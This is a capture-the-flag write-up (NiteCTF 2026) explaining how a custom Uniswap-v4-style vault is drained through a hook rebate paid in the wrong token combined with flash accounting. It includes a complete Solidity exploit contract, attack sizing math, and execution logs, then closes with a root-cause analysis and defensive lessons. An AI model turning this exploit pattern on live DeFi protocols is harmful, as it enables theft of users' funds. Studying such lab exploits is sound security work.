@@ -1,0 +1,337 @@
+---
+title: "Hooks Exchange Service: Draining a Uniswap-v4-Style Vault With a Hook Rebate"
+description: "A swap hook paid a 0.15% rebate computed from raw input units but denominated it in the output token, turning the vault's flash accounting into a free WETH printer."
+locale: en
+category: misc
+competition: NiteCTF 2026
+difficulty: hard
+author: sakuya0x378
+publishedAt: 2026-12-14
+tags: [web3, solidity, defi, uniswap-v4, hooks, amm, smart-contracts]
+featured: false
+draft: false
+---
+
+## Introduction
+
+This challenge shipped a small DeFi stack: a Uniswap-v4-style pool vault, two tokens
+(WETH and a mock ERC-20 called NITE), and a swap hook that hands out a "reward rebate".
+The objective was simple to state and nasty to execute:
+
+> Drain WETH from the vault until its balance drops below 1 ether.
+
+The handout contained five Solidity files: `Setup.sol`, `Vault.sol`, `RewardHook.sol`,
+`ERC20.sol`, and `WETH.sol`. Everything was custom, so there was no known CVE to copy.
+The bug had to be found in the accounting.
+
+## Initial Analysis
+
+`Setup` deploys the whole system and seeds a single liquidity pool:
+
+```solidity
+vault = new Vault();
+weth  = new WETH();
+nite  = new TOKEN();
+hook  = new RewardHook(address(vault));
+
+weth.deposit{value: 100 ether}();
+
+// poolKey = (token0, token1, hook, 3000)
+if (t0 == address(weth)) {
+    vault.initialize(poolKey, 100 ether, 100_000 ether);
+} else {
+    vault.initialize(poolKey, 100_000 ether, 100 ether);
+}
+
+function isSolved() external view returns (bool) {
+    return weth.balanceOf(address(vault)) < 1 ether;
+}
+```
+
+So the vault starts with **100 WETH** and **100,000 NITE**, fee tier `3000` (0.30%).
+Token ordering is address-sorted, so we cannot assume which token is `token0` — the
+exploit has to work either way.
+
+The `Vault` implements the usual Uniswap-v4 flash-accounting pattern:
+
+- `unlock(data)` sets a transient `LOCK`, calls back into the caller's `unlockCallback`,
+  and afterwards requires an internal `NZ_COUNT` counter to be zero (all deltas settled).
+- `swap(...)` updates `reserve0/reserve1` and records *per-user deltas* instead of moving
+  tokens immediately.
+- `settle(token)` pulls tokens in to clear a negative delta.
+- `take(token, amt)` pushes tokens out against a positive delta.
+
+The hook interface adds two calls around every swap:
+
+```solidity
+interface IHook {
+    function beforeSwap(PoolKey calldata key, bool zeroForOne, int256 amt) external returns (int256);
+    function afterSwap(PoolKey calldata key, bool zeroForOne, int256 amt, int256 delta) external returns (int256);
+}
+```
+
+`beforeSwap` is called before reserves are updated, `afterSwap` after.
+
+## Investigation
+
+The hook is the only non-standard component, so it got the most attention.
+
+```solidity
+function beforeSwap(PoolKey calldata key, bool, int256 amt) external onlyVault returns (int256) {
+    if (amt > 0) {
+        uint256 rebate = uint256(amt) * key.fee / 1e6 / 2;
+        uint256 cur;
+        assembly { cur := tload(REBATE_SLOT) }
+        if (cur == 0) {
+            assembly { tstore(REBATE_SLOT, rebate) }
+        }
+    }
+    return 0;
+}
+
+function afterSwap(PoolKey calldata key, bool, int256, int256 delta) external onlyVault returns (int256) {
+    bytes32 pid = keccak256(abi.encode(key.token0, key.token1, key.hook, key.fee));
+    if (delta < 0) {
+        points[pid] += uint256(-delta) / 1e15;
+    }
+
+    uint256 rebate;
+    assembly {
+        rebate := tload(REBATE_SLOT)
+        tstore(REBATE_SLOT, 0)
+    }
+    return int256(rebate);
+}
+```
+
+The rebate is `amtIn * 0.003 / 2 = 0.15%` of the **raw input amount**. Back in the vault,
+that return value is subtracted from the output delta:
+
+```solidity
+if (key.hook != address(0)) {
+    int256 outDelta = zeroForOne ? a1 : a0;
+    int256 hd = IHook(key.hook).afterSwap(key, zeroForOne, amtIn, outDelta);
+    if (zeroForOne) a1 -= hd;
+    else a0 -= hd;
+}
+```
+
+Because `a1` (or `a0`) is negative for the output side, subtracting a positive `hd` makes it
+*more negative*, and `_apply(tokenOut, msg.sender, -a1)` credits the user `out + rebate`.
+Crucially, `p.reserveOut` was only reduced by `out`, not by `out + rebate`. The pool's books
+and the vault's real token balance immediately disagree.
+
+### The first dead end: round-tripping
+
+At a glance the rebate looks like a small loyalty perk. Cycling WETH into NITE and back
+loses money to the 0.30% fee twice, while the rebate (0.15%) barely covers one leg. My first
+simulation confirmed a round trip is a net loss.
+
+### The actual bug: unit confusion
+
+The rebate is a fraction of the **input token's raw units**, but it is paid in the
+**output token**. Those are different assets with wildly different supplies:
+
+| token | supply in pool | decimals | raw units |
+|-------|----------------|----------|-----------|
+| WETH  | 100            | 18       | 1e20      |
+| NITE  | 100,000        | 18       | 1e23      |
+
+For a **NITE -> WETH** swap, the hook pays
+
+```
+rebate = 0.0015 * NITE_in   (denominated in WETH raw units)
+```
+
+The fair value of 1 NITE is only about `0.001 WETH`, so the rebate is `0.0015 WETH` —
+**1.5x the entire value of the input, before the AMM output is even counted.** Every
+NITE -> WETH swap prints money in the output token.
+
+The remaining problem was that the player holds zero NITE. The vault's flash accounting
+solves that for us: swaps do not require the input tokens to be present at swap time, only
+that deltas net to zero by the end of `unlock`. So we can "borrow" NITE with a WETH -> NITE
+swap, never settle the phantom WETH side, and let the profitable NITE -> WETH leg cover it.
+
+## Solution
+
+Everything happens inside a single `unlock` callback, in one transaction:
+
+1. `swap(WETH -> NITE, a)` — creates a NITE credit and a WETH delta of `-a`, but no tokens
+   are moved yet.
+2. Read `deltas[nite][us]` and `take` that NITE out (this is the borrowed liquidity).
+3. `approve` the vault for NITE.
+4. `swap(NITE -> WETH, stash)` — the hook pays the oversized WETH rebate.
+5. `settle(nite)` — return the borrowed NITE, clearing its delta.
+6. `take(weth, netWethDelta)` — the WETH delta is now positive, so take it all.
+
+At the end both deltas are zero and `NZ_COUNT` is zero, so `unlock` succeeds.
+
+### Sizing the attack
+
+With reserves `rW = 100e18`, `rN = 100000e18`, fee `3000`, and input `a` WETH:
+
+```
+outN   = rN * (0.997 a) / (rW + 0.997 a)
+stash  = outN + 0.0015 a                 // NITE taken out
+outW   = rW' * (0.997 stash) / (rN' + 0.997 stash)
+rebate = 0.0015 stash                    // WETH
+net    = outW + rebate - a
+```
+
+`net` is the WETH actually removed. The only constraints are `stash <= NITE balance` and
+`net <= WETH balance`. A bigint binary search over `a` found:
+
+```
+a      = 203.042263211050678452 WETH   (never actually paid)
+outN   = 66934.840149 NITE
+stash  = 66935.144712 NITE             (taken, then returned via settle)
+outW   = 202.639546 WETH
+rebate = 100.402717 WETH
+net    = 100.000000 WETH               (exactly the vault's balance)
+```
+
+The rebate alone (100.40 WETH) is larger than the entire pool's WETH reserve. The AMM output
+plus rebate pays back the phantom `a` and still drains the vault to zero.
+
+### Exploit contract
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.28;
+
+struct PoolKey { address token0; address token1; address hook; uint24 fee; }
+
+interface IVault {
+    function unlock(bytes calldata data) external returns (bytes memory);
+    function swap(PoolKey calldata key, bool zeroForOne, int256 amtIn) external returns (int256, int256);
+    function settle(address token) external returns (uint256);
+    function take(address token, uint256 amt) external;
+    function deltas(address token, address who) external view returns (int256);
+}
+
+interface IERC20Like {
+    function approve(address spender, uint256 amt) external returns (bool);
+}
+
+contract Exploit {
+    IVault public immutable vault;
+    address public immutable nite;
+    address public immutable weth;
+    PoolKey public key;
+
+    constructor(address _vault, PoolKey memory _key, address _nite, address _weth) {
+        vault = IVault(_vault);
+        key = _key;
+        nite = _nite;
+        weth = _weth;
+    }
+
+    function attack(uint256 a) external {
+        vault.unlock(abi.encode(a));
+    }
+
+    function unlockCallback(bytes calldata data) external returns (bytes memory) {
+        require(msg.sender == address(vault), "only vault");
+        uint256 a = abi.decode(data, (uint256));
+
+        bool wethIsToken0 = (key.token0 == weth);
+        bool niteIsToken0 = (key.token0 == nite);
+        require(wethIsToken0 != niteIsToken0, "bad token order");
+
+        // 1. Borrow NITE via flash accounting; WETH side is never settled.
+        vault.swap(key, wethIsToken0, int256(a));
+
+        int256 dn = vault.deltas(nite, address(this));
+        require(dn > 0, "no nite credited");
+        uint256 stash = uint256(dn);
+        vault.take(nite, stash);
+
+        IERC20Like(nite).approve(address(vault), stash);
+
+        // 2. Swap NITE back to WETH; the hook overpays the WETH rebate.
+        vault.swap(key, niteIsToken0, int256(stash));
+
+        // 3. Return the borrowed NITE.
+        vault.settle(nite);
+
+        // 4. Take the net-positive WETH.
+        int256 dw = vault.deltas(weth, address(this));
+        if (dw > 0) vault.take(weth, uint256(dw));
+        return "";
+    }
+}
+```
+
+### Running it
+
+```text
+Player:       0xeD35991115a222187d60bb351692B0D7919bED32
+pool:         token0 = NITE, token1 = WETH, fee = 3000
+reserve WETH: 100.0
+reserve NITE: 100000.0
+chosen a:     203.042263211050678452 WETH
+Deploying exploit...
+Exploit deployed: 0x0423bB02b3E8113fff3dd3Ca1d60A1e6542579be
+Executing attack...
+attack tx:    0xb58663bb1cf393b818b21ea62e1f9d4f7fa6dc2911b54d5eef3f24b6e4830989
+gasUsed:      232400
+vault WETH left: 0.0
+isSolved: true
+```
+
+Verification with an independent `eth_call`:
+
+```bash
+cast call $SETUP "isSolved()(bool)" --rpc-url $RPC
+# true
+
+cast call $WETH "balanceOf(address)(uint256)" $VAULT --rpc-url $RPC
+# 0
+```
+
+The platform's `isSolved()` returned `true`, so the challenge was complete. No flag string
+was exposed by the contract; the platform performs the balance check itself.
+
+> **Infrastructure note:** the provided RPC rejected JSON-RPC batch arrays
+> (`'list' object has no attribute 'get'`). With ethers v6 this means constructing the
+> provider as `new JsonRpcProvider(url, undefined, { batchMaxCount: 1, batchStallTime: 0 })`.
+> The chain also needed Cancun for EIP-1153 `tload`/`tstore`; local reproduction used
+> `anvil --hardfork cancun`.
+
+## Root Cause
+
+Two independent mistakes combine into a drain:
+
+1. **Unit / denomination confusion in the hook.** `rebate` is computed from the raw input
+   amount (`amt * fee / 1e6 / 2`) but returned as if it were denominated in the output
+   token. The value of a raw unit of the input and a raw unit of the output are unrelated,
+   so a high-supply input token makes the rebate arbitrarily valuable in a scarce output
+   token.
+
+2. **Reserve accounting ignores the hook delta.** The vault credits the user `out + rebate`
+   but only reduces the pool reserve by `out`. The hook therefore mints claims on tokens
+   that the pool never accounted for, and the invariant between reserves and real balances
+   silently breaks. Once the hook can return an arbitrary positive delta, the vault becomes
+   insolvent by design.
+
+The flash-accounting layer is what makes it capital-free, but it is not itself the bug. It
+only removes the requirement to own the input token before exploiting the mispriced rebate.
+
+## Lessons Learned
+
+- When a hook returns a delta, verify the delta is denominated in exactly the token the
+  vault will credit. "Input amount times rate" is meaningless unless the rate is a price,
+  not a fee fraction.
+- Reserve updates must include every token that leaves the vault, including value added or
+  removed by hooks. If `take` can move more than `reserve` decreased, the pool is broken.
+- Decimal and supply asymmetry is an attack surface. A 1000x supply ratio turned a 0.15%
+  rebate into a 150% payout in the scarce asset. Always simulate swaps with extreme
+  token ratios.
+- Flash accounting turns any mispricing into an atomic, uncollateralized attack. Assume an
+  attacker can borrow unlimited pool inventory within one transaction.
+
+## References
+
+- [Uniswap v4 hooks documentation](https://docs.uniswap.org/contracts/v4/overview)
+- [EIP-1153: Transient Storage Opcodes](https://eips.ethereum.org/EIPS/eip-1153)
+- [Uniswap v4 flash accounting and unlock callback](https://docs.uniswap.org/contracts/v4/concepts/flash-accounting)
